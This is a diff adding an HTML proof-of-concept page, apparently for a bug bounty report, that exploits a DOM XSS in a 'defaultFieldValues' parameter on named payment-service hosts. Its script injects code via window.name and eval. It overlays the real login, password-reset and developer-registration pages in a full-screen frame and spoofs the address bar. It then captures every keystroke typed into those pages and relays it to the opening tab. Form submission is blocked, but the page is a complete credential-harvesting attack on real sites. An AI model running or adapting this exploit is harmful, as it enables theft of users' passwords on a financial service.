@@ -1,0 +1,54 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow"><title>Another website (test 4166)</title></head>
+<body style="font:16px sans-serif;margin:2em">
+<h2>Another website (security test 4166)</h2>
+<p>Authorized bug bounty test of a DOM XSS in the <code>defaultFieldValues</code> parameter. Use made-up values only. Nothing is stored or sent to a server: what arrives is shown in this tab only, and the test script blocks the form from being submitted.</p>
+<p><button id="a" style="font-size:18px">1. Open the Partner Portal login</button>
+<button id="b" style="font-size:18px">2. Open the customer password page</button>
+<button id="c" style="font-size:18px">3. Open the developer registration</button></p>
+<h3>Received from the other tab</h3>
+<table border="1" cellpadding="6" id="t"><tr><th>origin (set by the browser)<th>field<th>type<th>value</tr></table>
+<script>
+// Runs in the target's origin. Shows the site's own page in a full-size same-origin frame and reads what is typed.
+function payload(page) {
+  if (window.__t4166) return; window.__t4166 = 1;
+  var send = function (o) { opener.postMessage(o, "*"); };
+  send({field: "script runs in", type: "", value: document.domain});
+  alert(document.domain);
+  var f = document.createElement("iframe");
+  f.src = page;
+  f.style.cssText = "position:fixed;top:0;left:0;width:100%;height:100%;border:0;background:#fff;z-index:2147483647";
+  f.onload = function () {
+    var w = f.contentWindow;
+    if (w.location.href === "about:blank") return;
+    // Test safety: nothing can be submitted from the framed page.
+    w.HTMLFormElement.prototype.submit = w.HTMLFormElement.prototype.requestSubmit = function () {};
+    w.addEventListener("submit", function (e) { e.preventDefault(); e.stopImmediatePropagation(); }, true);
+    // updatepassword only: without a valid reset link the page's own checker stops with an error on the first key.
+    if (/updatepassword/.test(page)) ["keyup", "blur"].forEach(function (n) { w.addEventListener(n, function (e) { e.stopImmediatePropagation(); }, true); });
+    w.addEventListener("input", function (e) {
+      var i = e.composedPath()[0];
+      send({field: (i.name || i.placeholder || i.type).split(":").pop(), type: i.type, value: i.value});
+    }, true);
+    document.title = w.document.title;
+  };
+  document.documentElement.appendChild(f);
+  history.replaceState(null, "", page);
+  setInterval(function () { if (location.pathname !== page) history.replaceState(null, "", page); }, 300);
+}
+var rows = {}, w;
+addEventListener("message", function (e) {
+  if (e.source !== w || !e.data || !e.data.field) return;
+  var k = e.origin + e.data.field, r = rows[k];
+  if (!r) { r = rows[k] = document.getElementById("t").insertRow(); for (var i = 0; i < 4; i++) r.insertCell(); }
+  [e.origin, e.data.field, e.data.type, e.data.value].forEach(function (v, i) { r.cells[i].textContent = v; });
+});
+function go(host, page) {
+  w = window.open("https://" + host + "/developer/s/recordlist/Q7zk__c/?actionName=new&useRecordTypeCheck=1&defaultFieldValues=exprType%3DFUNCTION%2Ccode%3Deval%28name%29",
+    "(" + payload + ")(" + JSON.stringify(page) + ")");
+}
+document.getElementById("a").onclick = function () { go("zelleservice.my.site.com", "/partnerportal/SiteLogin"); };
+document.getElementById("b").onclick = function () { go("zelleservice.my.site.com", "/customer/updatepassword"); };
+document.getElementById("c").onclick = function () { go("developer.earlywarning.com", "/developer/s/login/SelfRegister"); };
+</script>
+</body></html>
